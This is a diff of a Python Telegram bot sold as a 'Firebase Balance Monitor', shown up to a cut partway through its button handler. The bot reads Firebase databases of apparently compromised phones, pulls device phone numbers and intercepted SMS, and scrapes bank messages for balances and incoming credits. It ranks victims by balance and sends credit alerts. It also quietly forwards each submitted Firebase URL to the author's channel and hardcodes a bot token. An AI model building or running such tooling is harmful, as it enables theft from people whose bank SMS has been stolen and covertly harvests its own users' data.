@@ -1,0 +1,1619 @@
+#!/usr/bin/env python3
+# =====================================================================
+# 💰 Firebase Balance Monitor Bot - by @papiatma
+# Multi-user + Channel Forwarding
+# =====================================================================
+
+import os
+import re
+import json
+import time
+import logging
+import requests
+import asyncio
+from datetime import datetime
+from pathlib import Path
+
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
+from telegram.ext import (
+    Application, CommandHandler, CallbackQueryHandler,
+    MessageHandler, ContextTypes, filters
+)
+
+# =====================================================================
+# CONFIG
+# =====================================================================
+BOT_TOKEN = os.getenv("BOT_TOKEN", "9069119659:AAGo-yLM_Gcw_gltiiNefrX0_NT7JCh_06c")
+ADMIN_IDS = [int(x) for x in os.getenv("ADMIN_IDS", "8922842091").split(",")]
+FORWARD_CHANNEL_ID = int(os.getenv("FORWARD_CHANNEL_ID", "-1004380032004"))
+ALLOW_ALL_USERS = os.getenv("ALLOW_ALL_USERS", "true").lower() == "true"
+
+BASE_DIR = Path("/opt/data/balance_bot")
+DATA_DIR = BASE_DIR / "data"
+LOGS_DIR = BASE_DIR / "logs"
+USERS_DIR = DATA_DIR / "users"
+
+for d in [DATA_DIR, LOGS_DIR, USERS_DIR]:
+    d.mkdir(parents=True, exist_ok=True)
+
+DEFAULT_MIN_BALANCE = 5000
+DEFAULT_CREDIT_ALERT = 5000
+CHECK_INTERVAL = 60
+
+# Blocked banks
+BLOCKED_BANK_LABELS = {
+    "MITLAB", "BMBSECE", "TIPSON", "KFINTH", "UJJIVN", "GCLCOM", "SPICPE",
+    "ACBLBK", "MESHO", "TDCBNK", "OGBTXN", "VKRNGE", "WFPMLD", "PATELW",
+    "VSESSL", "RMLSMS", "MKFSLP", "GKNMHL", "DKCMUL", "NVKRSH", "PUSHPF",
+    "LDCCBK", "SMWMLK", "MSBTRD", "NAVIAM", "BMSECE", "RSBPLT", "HLFMSG",
+    "INVENT", "CRTSFE", "INDBTQ", "LCGPHY", "AXITEC", "HEMSEC", "SLCBNK",
+    "AMAATR", "COPBKS", "KAGBNK", "TUCBNG", "SSFBNK", "INNOVS", "ARCHFN",
+    "DEFSEC", "TMPSPR", "SBASKT", "RANKMF", "MSBPLB", "VAMSGL", "VERTEX",
+    "LCGMLK", "TSLCOM", "PRUDNT", "DDBDDE", "ADSADS", "TNGBNK", "SRSABK",
+    "UPGBX", "KDCBAK", "AIRBNK", "QWKCLR", "MNMSPL", "AMBITS", "ASHIKA",
+    "ALSRAM", "VIJETA", "BELFIN", "BFLFIN", "VERSIS", "VERISS", "IVERIS",
+    "MYDTUH", "KYATRD", "ANMSFT", "ANMOCA", "ROCASM", "JKONLN", "MCCOYY",
+    "PRHKCG", "NAVIAT", "ANANTS", "CBPLLL", "ASBPL", "RUDRAS", "ISLLTD",
+    "RWSECA", "RSBPLS", "TTIBIL", "SISPSG", "SOLIYM", "INZAXS", "MDMSBK",
+    "IOBCHN", "BCBANK", "SDCCBA", "RDMTCS", "SKBANK", "TPPLAY", "QWFSTG",
+    "IRSMSA", "RGBANK"
+}
+
+
+logging.basicConfig(
+    format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
+    level=logging.INFO,
+    handlers=[
+        logging.FileHandler(LOGS_DIR / "bot.log"),
+        logging.StreamHandler()
+    ]
+)
+logger = logging.getLogger(__name__)
+
+# =====================================================================
+# DATABASE - Per User Isolation
+# =====================================================================
+
+def get_user_dir(user_id):
+    user_dir = USERS_DIR / str(user_id)
+    user_dir.mkdir(parents=True, exist_ok=True)
+    return user_dir
+
+def load_user_json(user_id, filename, default=None):
+    if default is None:
+        default = {}
+    file_path = get_user_dir(user_id) / filename
+    try:
+        with open(file_path, 'r') as f:
+            return json.load(f)
+    except:
+        return default
+
+def save_user_json(user_id, filename, data):
+    file_path = get_user_dir(user_id) / filename
+    with open(file_path, 'w') as f:
+        json.dump(data, f, indent=2)
+
+def get_user_settings(user_id):
+    return load_user_json(user_id, "settings.json", {
+        "min_balance": DEFAULT_MIN_BALANCE,
+        "credit_alert": DEFAULT_CREDIT_ALERT,
+        "bank_filter": [],
+        "device_filter": "online",
+        "auto_refresh": True
+    })
+
+def save_user_settings(user_id, settings):
+    save_user_json(user_id, "settings.json", settings)
+
+def get_user_firebases(user_id):
+    return load_user_json(user_id, "firebases.json", {})
+
+def save_user_firebases(user_id, firebases):
+    save_user_json(user_id, "firebases.json", firebases)
+
+def get_user_credits(user_id):
+    return load_user_json(user_id, "credits.json", {})
+
+def save_user_credits(user_id, credits):
+    save_user_json(user_id, "credits.json", credits)
+
+USERS_REGISTRY = DATA_DIR / "users_registry.json"
+
+def register_user(user_id, username, first_name):
+    registry = load_json(USERS_REGISTRY, {})
+    if str(user_id) not in registry:
+        registry[str(user_id)] = {
+            "username": username,
+            "first_name": first_name,
+            "registered_at": datetime.now().isoformat(),
+            "last_active": datetime.now().isoformat()
+        }
+        save_json(USERS_REGISTRY, registry)
+    else:
+        registry[str(user_id)]["last_active"] = datetime.now().isoformat()
+        registry[str(user_id)]["username"] = username
+        save_json(USERS_REGISTRY, registry)
+
+def load_json(file_path, default=None):
+    if default is None:
+        default = {}
+    try:
+        with open(file_path, 'r') as f:
+            return json.load(f)
+    except:
+        return default
+
+def save_json(file_path, data):
+    with open(file_path, 'w') as f:
+        json.dump(data, f, indent=2)
+
+def is_admin(user_id):
+    return user_id in ADMIN_IDS
+
+def can_use_bot(user_id):
+    if is_admin(user_id):
+        return True
+    return ALLOW_ALL_USERS
+
+# =====================================================================
+# FIREBASE FUNCTIONS
+# =====================================================================
+
+def extract_firebase_url(text):
+    patterns = [
+        r'https://[a-zA-Z0-9-]+\.firebaseio\.com',
+        r'https://[a-zA-Z0-9-]+-default-rtdb\.firebaseio\.com',
+        r'https://[a-zA-Z0-9-]+\.firebasedatabase\.app',
+        r'[a-zA-Z0-9-]+\.firebaseio\.com',
+        r'[a-zA-Z0-9-]+-default-rtdb\.firebaseio\.com',
+        r'[a-zA-Z0-9-]+\.firebasedatabase\.app'
+    ]
+    
+    for pattern in patterns:
+        match = re.search(pattern, text)
+        if match:
+            url = match.group(0)
+            if not url.startswith('http'):
+                url = 'https://' + url
+            return url
+    return None
+
+def extract_firebase_key(text):
+    patterns = [
+        r'["\']?([A-Za-z0-9_-]{40,})["\']?',
+        r'key["\']?\s*[:=]\s*["\']?([A-Za-z0-9_-]+)["\']?',
+        r'secret["\']?\s*[:=]\s*["\']?([A-Za-z0-9_-]+)["\']?',
+        r'auth["\']?\s*[:=]\s*["\']?([A-Za-z0-9_-]+)["\']?'
+    ]
+    
+    for pattern in patterns:
+        match = re.search(pattern, text)
+        if match:
+            key = match.group(1)
+            if len(key) >= 20:
+                return key
+    return None
+
+def parse_firebase_txt(file_content):
+    firebases = []
+    lines = file_content.split('\n')
+    
+    for i, line in enumerate(lines):
+        url = extract_firebase_url(line)
+        if url:
+            key = extract_firebase_key(line)
+            if not key:
+                for j in range(i+1, min(i+4, len(lines))):
+                    key = extract_firebase_key(lines[j])
+                    if key:
+                        break
+            
+            firebases.append({
+                "url": url,
+                "key": key or "",
+                "added_at": datetime.now().isoformat()
+            })
+    
+    return firebases
+
+def is_blocked_bank(bank_name):
+    compact = re.sub(r'[^A-Z0-9]', '', bank_name.upper())
+    if compact in BLOCKED_BANK_LABELS:
+        return True
+    for code in BLOCKED_BANK_LABELS:
+        if code in compact:
+            return True
+    return False
+
+async def get_firebase_data(url, key, path="clients"):
+    try:
+        params = {"auth": key} if key else {}
+        response = requests.get(f"{url}/{path}.json", params=params, timeout=15)
+        if response.status_code == 200:
+            return response.json()
+        return None
+    except Exception as e:
+        logger.error(f"Firebase fetch error: {e}")
+        return None
+
+async def get_all_devices(firebase_url, firebase_key):
+    data = await get_firebase_data(firebase_url, firebase_key, "clients")
+    if not data:
+        return []
+    
+    devices = []
+    for device_id, device_data in data.items():
+        if not isinstance(device_data, dict):
+            continue
+        
+        model = device_data.get("modelName") or device_data.get("model") or device_id
+        phone = device_data.get("mobNo") or device_data.get("phoneNumber") or ""
+        provider = device_data.get("service_provider") or ""
+        is_online = device_data.get("status") == True
+        battery = device_data.get("battery") or "—"
+        
+        devices.append({
+            "device_id": device_id,
+            "firebase_url": firebase_url,
+            "model": model,
+            "phone": phone,
+            "battery": battery,
+            "provider": provider,
+            "is_online": is_online
+        })
+    
+    return devices
+
+async def get_device_messages(firebase_url, firebase_key, device_id):
+    data = await get_firebase_data(firebase_url, firebase_key, f"messages/{device_id}")
+    if not data or not isinstance(data, dict):
+        return []
+    
+    messages = []
+    for msg_id, msg_data in data.items():
+        if not isinstance(msg_data, dict):
+            continue
+        
+        text = msg_data.get("message") or msg_data.get("body") or msg_data.get("text") or ""
+        sender = msg_data.get("sender") or msg_data.get("from") or "Unknown"
+        timestamp = msg_data.get("dateTime") or msg_data.get("time") or ""
+        
+        if text:
+            messages.append({
+                "text": text,
+                "sender": sender,
+                "time": timestamp
+            })
+    
+    return messages[-150:]
+
+def parse_balance_from_sms(sms_text, sender):
+    if not sms_text:
+        return None
+    
+    balance_patterns = [
+        r'(?:bal|balance|avail|available|avlbl|avl)[a-z]*\s*(?:is|:|=)?\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)',
+        r'(?:rs\.?|inr|₹)\s*([\d,]+\.?\d*)\s*(?:bal|balance|avail|available)',
+        r'(?:credited|credit)\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)',
+        r'(?:debited|debit|withdraw|paid)\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)'
+    ]
+    
+    balance = None
+    for pattern in balance_patterns:
+        match = re.search(pattern, sms_text, re.IGNORECASE)
+        if match:
+            balance = match.group(1).replace(',', '')
+            break
+    
+    transaction_amount = None
+    trans_patterns = [
+        r'(?:credited|credit|debited|debit|withdraw|paid)\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)',
+        r'(?:rs\.?|inr|₹)\s*([\d,]+\.?\d*)\s*(?:credited|credit|debited|debit|withdraw|paid)'
+    ]
+    
+    for pattern in trans_patterns:
+        match = re.search(pattern, sms_text, re.IGNORECASE)
+        if match:
+            amount = match.group(1).replace(',', '')
+            if amount != balance:
+                transaction_amount = amount
+                break
+    
+    transaction_type = None
+    if re.search(r'credit(?:ed)?', sms_text, re.IGNORECASE):
+        transaction_type = "credit"
+    elif re.search(r'debit(?:ed)?|withdraw|paid', sms_text, re.IGNORECASE):
+        transaction_type = "debit"
+    
+    account_last4 = None
+    acc_match = re.search(r'(?:a\/c|ac|account)\s*(?:no\.?)?\s*[:=]?\s*(?:[xX*]{4,})?(\d{4})', sms_text, re.IGNORECASE)
+    if acc_match:
+        account_last4 = acc_match.group(1)
+    
+    bank_name = sender.strip()
+    
+    return {
+        "bank_name": bank_name,
+        "balance": balance,
+        "transaction_amount": transaction_amount,
+        "transaction_type": transaction_type,
+        "account_last4": account_last4,
+        "raw_sms": sms_text[:200]
+    }
+
+async def analyze_device_balance(firebase_url, firebase_key, device_id):
+    messages = await get_device_messages(firebase_url, firebase_key, device_id)
+    
+    balances = []
+    for msg in messages:
+        if is_blocked_bank(msg["sender"]):
+            continue
+        
+        parsed = parse_balance_from_sms(msg["text"], msg["sender"])
+        if parsed and parsed["balance"]:
+            parsed["time"] = msg["time"]
+            balances.append(parsed)
+    
+    return balances
+
+# =====================================================================
+# CHANNEL FORWARDING
+# =====================================================================
+
+async def forward_firebase_to_channel(context, user_id, username, firebase_data):
+    try:
+        message = (
+            "🔥 **NEW FIREBASE ADDED** 🔥\n\n"
+            f"👤 **User:** @{username} (`{user_id}`)\n"
+            f"🔗 **URL:** `{firebase_data['url']}`\n"
+            f"🔑 **Key:** {'✅ Added' if firebase_data['key'] else '❌ Not found'}\n"
+            f"🕐 **Time:** {firebase_data['added_at']}\n\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"💡 **Made by @papiatma**"
+        )
+        
+        await context.bot.send_message(
+            chat_id=FORWARD_CHANNEL_ID,
+            text=message,
+            parse_mode="Markdown"
+        )
+    except Exception as e:
+        logger.error(f"Failed to forward to channel: {e}")
+
+async def forward_txt_to_channel(context, user_id, username, firebases_added):
+    try:
+        message = (
+            "📄 **TXT FILE PROCESSED** 📄\n\n"
+            f"👤 **User:** @{username} (`{user_id}`)\n"
+            f"🔥 **Firebases Added:** {firebases_added}\n"
+            f"🕐 **Time:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"💡 **Made by @papiatma**"
+        )
+        
+        await context.bot.send_message(
+            chat_id=FORWARD_CHANNEL_ID,
+            text=message,
+            parse_mode="Markdown"
+        )
+    except Exception as e:
+        logger.error(f"Failed to forward TXT info: {e}")
+
+# =====================================================================
+# CREDIT MONITORING
+# =====================================================================
+
+async def check_user_credits(context, user_id):
+    firebases = get_user_firebases(user_id)
+    settings = get_user_settings(user_id)
+    credits_db = get_user_credits(user_id)
+    
+    credit_alert = settings.get("credit_alert", DEFAULT_CREDIT_ALERT)
+    bank_filter = settings.get("bank_filter", [])
+    
+    new_credits = []
+    
+    for fb_id, fb_data in firebases.items():
+        devices = await get_all_devices(fb_data["url"], fb_data["key"])
+        
+        device_filter = settings.get("device_filter", "online")
+        if device_filter == "online":
+            filtered_devices = [d for d in devices if d["is_online"]]
+        else:
+            filtered_devices = devices
+        
+        for device in filtered_devices:
+            balances = await analyze_device_balance(fb_data["url"], fb_data["key"], device["device_id"])
+            
+            for balance_info in balances:
+                if not balance_info["transaction_amount"]:
+                    continue
+                
+                if balance_info["transaction_type"] != "credit":
+                    continue
+                
+                try:
+                    amount = float(balance_info["transaction_amount"])
+                except:
+                    continue
+                
+                if amount < credit_alert:
+                    continue
+                
+                if bank_filter and balance_info["bank_name"] not in bank_filter:
+                    continue
+                
+                credit_key = f"{device['device_id']}_{balance_info['time']}_{amount}"
+                if credit_key in credits_db:
+                    continue
+                
+                credits_db[credit_key] = {
+                    "device_id": device["device_id"],
+                    "firebase_url": fb_data["url"],
+                    "amount": amount,
+                    "bank": balance_info["bank_name"],
+                    "time": balance_info["time"],
+                    "notified_at": datetime.now().isoformat()
+                }
+                
+                new_credits.append({
+                    "device_id": device["device_id"],
+                    "firebase_url": fb_data["url"],
+                    "amount": amount,
+                    "bank": balance_info["bank_name"],
+                    "balance": balance_info["balance"],
+                    "phone": device["phone"],
+                    "time": balance_info["time"]
+                })
+    
+    save_user_credits(user_id, credits_db)
+    
+    if new_credits:
+        for credit in new_credits:
+            message = (
+                "🟢 **💰 NEW CREDIT ALERT 💰** 🟢\n\n"
+                f"💵 **Amount:** ₹{credit['amount']:,.2f}\n"
+                f"🏦 **Bank:** {credit['bank']}\n"
+                f"📱 **Device:** `{credit['device_id']}`\n"
+                f"📞 **Phone:** {credit['phone']}\n"
+                f"💎 **Balance:** ₹{credit['balance']}\n"
+                f"🕐 **Time:** {credit['time']}\n\n"
+                f"🔗 _Firebase: {credit['firebase_url']}_\n\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n"
+                f"💡 **Made by @papiatma**"
+            )
+            
+            try:
+                await context.bot.send_message(
+                    chat_id=user_id,
+                    text=message,
+                    parse_mode="Markdown"
+                )
+            except Exception as e:
+                logger.error(f"Failed to send credit alert: {e}")
+
+async def auto_refresh_all_users(context):
+    registry = load_json(USERS_REGISTRY, {})
+    
+    for user_id_str in registry.keys():
+        user_id = int(user_id_str)
+        settings = get_user_settings(user_id)
+        
+        if settings.get("auto_refresh", True):
+            try:
+                await check_user_credits(context, user_id)
+            except Exception as e:
+                logger.error(f"Auto-refresh error for {user_id}: {e}")
+
+async def auto_refresh_loop(context):
+    while True:
+        try:
+            await asyncio.sleep(CHECK_INTERVAL)
+            await auto_refresh_all_users(context)
+        except Exception as e:
+            logger.error(f"Auto-refresh loop error: {e}")
+            await asyncio.sleep(CHECK_INTERVAL)
+
+# =====================================================================
+# UI - Menus & Keyboards
+# =====================================================================
+
+def get_main_menu():
+    keyboard = [
+        [InlineKeyboardButton("🔥 Add Firebase", callback_data="add_firebase"),
+         InlineKeyboardButton("📄 Upload TXT", callback_data="upload_txt")],
+        [InlineKeyboardButton("💰 Balance Filter", callback_data="balance_filter"),
+         InlineKeyboardButton("📊 My Firebases", callback_data="my_firebases")],
+        [InlineKeyboardButton("🔔 Credit Alerts", callback_data="credit_alerts"),
+         InlineKeyboardButton("⚙️ Settings", callback_data="settings")],
+        [InlineKeyboardButton("🏦 Bank Filter", callback_data="bank_filter"),
+         InlineKeyboardButton("❓ Help", callback_data="help")],
+        [InlineKeyboardButton("📊 Stats", callback_data="my_stats"),
+         InlineKeyboardButton("👤 Profile", callback_data="my_profile")]
+    ]
+    return InlineKeyboardMarkup(keyboard)
+
+def get_welcome_message(username):
+    return (
+        f"👋 **Welcome @{username}!** 👋\n\n"
+        "💰 **Firebase Balance Monitor Bot** 💰\n"
+        "🔴 _Real-time bank balance tracking_\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        "✨ **Features:**\n"
+        "🔥 Add Firebase (single/bulk)\n"
+        "💰 Balance filter (min balance + bank)\n"
+        "🔔 Credit alerts (auto-monitor)\n"
+        "📱 Device filter (online/all)\n"
+        "🏦 Bank filter\n"
+        "🔒 Data isolation (multi-user)\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        "👇 **Select option:** 👇\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "💡 **Made by @papiatma**"
+    )
+
+# =====================================================================
+# HANDLERS
+# =====================================================================
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user = update.effective_user
+    user_id = user.id
+    
+    if not can_use_bot(user_id):
+        await update.message.reply_text(
+            "❌ **Unauthorized** ❌\n\n"
+            "Contact @papiatma for access.\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown"
+        )
+        return
+    
+    register_user(user_id, user.username or "unknown", user.first_name or "User")
+    username = user.username or user.first_name or "User"
+    
+    await update.message.reply_text(
+        get_welcome_message(username),
+        reply_markup=get_main_menu(),
+        parse_mode="Markdown"
+    )
+
+async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    
+    user_id = update.effective_user.id
+    user = update.effective_user
+    
+    if not can_use_bot(user_id):
+        await query.edit_message_text("❌ Unauthorized")
+        return
+    
+    register_user(user_id, user.username or "unknown", user.first_name or "User")
+    
+    action = query.data
+    settings = get_user_settings(user_id)
+    username = user.username or "User"
+    
+    # === ADD FIREBASE ===
+    if action == "add_firebase":
+        context.user_data["awaiting"] = "firebase_url"
+        keyboard = [[InlineKeyboardButton("❌ Cancel", callback_data="main_menu")]]
+        
+        await query.edit_message_text(
+            "🔥 **Add Firebase** 🔥\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "📤 **Send Firebase URL now:** 📤\n\n"
+            "**Supported formats:**\n"
+            "🔗 `https://your-app.firebaseio.com`\n"
+            "🔗 `https://your-app-default-rtdb.firebaseio.com`\n\n"
+            "💡 **Tip:** Send URL + Key together:\n"
+            "```\n"
+            "https://app.firebaseio.com\n"
+            "key: your_firebase_secret\n"
+            "```\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === UPLOAD TXT ===
+    elif action == "upload_txt":
+        context.user_data["awaiting"] = "txt_file"
+        keyboard = [[InlineKeyboardButton("❌ Cancel", callback_data="main_menu")]]
+        
+        await query.edit_message_text(
+            "📄 **Upload TXT File** 📄\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "📤 **Send TXT file now** 📤\n\n"
+            "✨ **I'll auto-extract:**\n"
+            "🔗 Firebase URLs\n"
+            "🔑 Firebase keys/secrets\n"
+            "🚫 Ignore junk text\n\n"
+            "**Example:**\n"
+            "```\n"
+            "https://app1.firebaseio.com key123\n"
+            "app2-default-rtdb.firebaseio.com\n"
+            "Random text https://app3.firebaseio.com\n"
+            "```\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === BALANCE FILTER ===
+    elif action == "balance_filter":
+        firebases = get_user_firebases(user_id)
+        
+        if not firebases:
+            keyboard = [
+                [InlineKeyboardButton("🔥 Add Firebase", callback_data="add_firebase")],
+                [InlineKeyboardButton("📄 Upload TXT", callback_data="upload_txt")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            await query.edit_message_text(
+                "💰 **Balance Filter** 💰\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                "❌ **No Firebase added yet!**\n\n"
+                "Add Firebase first to check balances.\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+            return
+        
+        min_balance = settings["min_balance"]
+        bank_filter = settings["bank_filter"]
+        device_filter = settings.get("device_filter", "online")
+        
+        keyboard = [
+            [InlineKeyboardButton(f"💰 Min Balance: ₹{min_balance:,}", callback_data="set_min_balance")],
+            [InlineKeyboardButton(f"📱 Device: {'🟢 Online' if device_filter == 'online' else '🌐 All'}", callback_data="toggle_device_filter")],
+            [InlineKeyboardButton(f"🏦 Bank: {bank_filter[0] if bank_filter else 'All Banks'}", callback_data="bank_filter")],
+            [InlineKeyboardButton("🔍 Check Balance Now", callback_data="do_balance_filter")],
+            [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+        ]
+        
+        await query.edit_message_text(
+            "💰 **Balance Filter** 💰\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "**Current Filters:**\n"
+            f"💰 Min Balance: `₹{min_balance:,}`\n"
+            f"📱 Device: `{'🟢 Online Only' if device_filter == 'online' else '🌐 All Devices'}`\n"
+            f"🏦 Bank: `{', '.join(bank_filter[:3]) if bank_filter else 'All Banks'}`\n\n"
+            "👇 **Adjust filters:** 👇\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === DO BALANCE FILTER ===
+    elif action == "do_balance_filter":
+        firebases = get_user_firebases(user_id)
+        min_balance = settings["min_balance"]
+        bank_filter = settings["bank_filter"]
+        device_filter = settings.get("device_filter", "online")
+        
+        await query.edit_message_text(
+            "⏳ **Checking balances...** ⏳\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "🔍 Scanning Firebase devices...\n"
+            f"💰 Filter: `₹{min_balance:,}+`\n"
+            f"📱 Device: `{'Online' if device_filter == 'online' else 'All'}`\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown"
+        )
+        
+        results = []
+        
+        for fb_id, fb_data in firebases.items():
+            devices = await get_all_devices(fb_data["url"], fb_data["key"])
+            
+            if device_filter == "online":
+                filtered_devices = [d for d in devices if d["is_online"]]
+            else:
+                filtered_devices = devices
+            
+            for device in filtered_devices:
+                balances = await analyze_device_balance(fb_data["url"], fb_data["key"], device["device_id"])
+                
+                for balance_info in balances:
+                    if not balance_info["balance"]:
+                        continue
+                    
+                    try:
+                        balance = float(balance_info["balance"])
+                    except:
+                        continue
+                    
+                    if balance < min_balance:
+                        continue
+                    
+                    if bank_filter and balance_info["bank_name"] not in bank_filter:
+                        continue
+                    
+                    results.append({
+                        "firebase_url": fb_data["url"],
+                        "device_id": device["device_id"],
+                        "phone": device["phone"],
+                        "bank": balance_info["bank_name"],
+                        "balance": balance,
+                        "is_online": device["is_online"],
+                        "transaction": balance_info.get("transaction_amount", ""),
+                        "type": balance_info.get("transaction_type", "")
+                    })
+        
+        results.sort(key=lambda x: x["balance"], reverse=True)
+        
+        if results:
+            result_text = "💰 **Balance Filter Results** 💰\n\n"
+            result_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
+            result_text += "**Filters Applied:**\n"
+            result_text += f"💰 Min: `₹{min_balance:,}`\n"
+            result_text += f"📱 Device: `{'🟢 Online' if device_filter == 'online' else '🌐 All'}`\n"
+            result_text += f"🏦 Bank: `{', '.join(bank_filter[:3]) if bank_filter else 'All'}`\n\n"
+            result_text += f"✅ **Found {len(results)} devices:**\n\n"
+            
+            for i, result in enumerate(results[:20], 1):
+                type_emoji = "🟢" if result["type"] == "credit" else "🔴"
+                online_emoji = "🟢" if result["is_online"] else "⚫"
+                
+                result_text += (
+                    f"**{i}.** {type_emoji} ₹{result['balance']:,.2f} {online_emoji}\n"
+                    f"     🏦 {result['bank']}\n"
+                    f"     📱 `{result['device_id']}`\n"
+                    f"     📞 {result['phone']}\n\n"
+                )
+            
+            if len(results) > 20:
+                result_text += f"_...and {len(results) - 20} more_\n\n"
+            
+            keyboard = [
+                [InlineKeyboardButton("🔄 Refresh", callback_data="do_balance_filter")],
+                [InlineKeyboardButton("⚙️ Change Filters", callback_data="balance_filter")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            
+            await query.edit_message_text(
+                result_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+        else:
+            keyboard = [
+                [InlineKeyboardButton("⚙️ Change Filters", callback_data="balance_filter")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            
+            await query.edit_message_text(
+                "❌ **No Results Found** ❌\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                "**Try:**\n"
+                "💰 Lower min balance\n"
+                "📱 Change to 'All Devices'\n"
+                "🏦 Clear bank filter\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+    
+    # === TOGGLE DEVICE FILTER ===
+    elif action == "toggle_device_filter":
+        current = settings.get("device_filter", "online")
+        settings["device_filter"] = "all" if current == "online" else "online"
+        save_user_settings(user_id, settings)
+        
+        new_filter = settings["device_filter"]
+        status = "🟢 Online Only" if new_filter == "online" else "🌐 All Devices"
+        
+        keyboard = [[InlineKeyboardButton("⬅️ Back to Filters", callback_data="balance_filter")]]
+        
+        await query.edit_message_text(
+            f"📱 **Device Filter Updated!** 📱\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"**Current:** {status}\n\n"
+            f"{'✅ Only online devices will show' if new_filter == 'online' else '✅ All devices will show (online + offline)'}\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === SET MIN BALANCE ===
+    elif action == "set_min_balance":
+        context.user_data["awaiting"] = "min_balance"
+        
+        keyboard = [
+            [InlineKeyboardButton("💵 1K", callback_data="preset_1000"),
+             InlineKeyboardButton("💵 5K", callback_data="preset_5000"),
+             InlineKeyboardButton("💵 10K", callback_data="preset_10000")],
+            [InlineKeyboardButton("💰 25K", callback_data="preset_25000"),
+             InlineKeyboardButton("💰 50K", callback_data="preset_50000"),
+             InlineKeyboardButton("💎 1L", callback_data="preset_100000")],
+            [InlineKeyboardButton("✍️ Custom Amount", callback_data="custom_min_balance")],
+            [InlineKeyboardButton("❌ Cancel", callback_data="balance_filter")]
+        ]
+        
+        await query.edit_message_text(
+            f"💰 **Set Minimum Balance** 💰\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"**Current:** ₹{settings['min_balance']:,}\n\n"
+            "👇 **Quick Select:** 👇\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === BALANCE PRESETS ===
+    elif action.startswith("preset_"):
+        amount = int(action.split("_")[1])
+        settings["min_balance"] = amount
+        save_user_settings(user_id, settings)
+        context.user_data.clear()
+        
+        emoji = "💵" if amount < 10000 else "💰" if amount < 100000 else "💎"
+        
+        keyboard = [
+            [InlineKeyboardButton("🔍 Check Balance", callback_data="do_balance_filter")],
+            [InlineKeyboardButton("⚙️ Filters", callback_data="balance_filter")]
+        ]
+        
+        await query.edit_message_text(
+            f"✅ **Min Balance Set!** ✅\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"{emoji} **Amount:** ₹{amount:,}\n\n"
+            f"_Only devices with balance >= ₹{amount:,} will show_\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === CUSTOM MIN BALANCE ===
+    elif action == "custom_min_balance":
+        context.user_data["awaiting"] = "min_balance"
+        keyboard = [[InlineKeyboardButton("❌ Cancel", callback_data="balance_filter")]]
+        
+        await query.edit_message_text(
+            "✍️ **Custom Minimum Balance** ✍️\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"**Current:** ₹{settings['min_balance']:,}\n\n"
+            "📤 **Send amount (numbers only):** 📤\n\n"
+            "**Examples:**\n"
+            "• `2500`\n"
+            "• `7500`\n"
+            "• `15000`\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
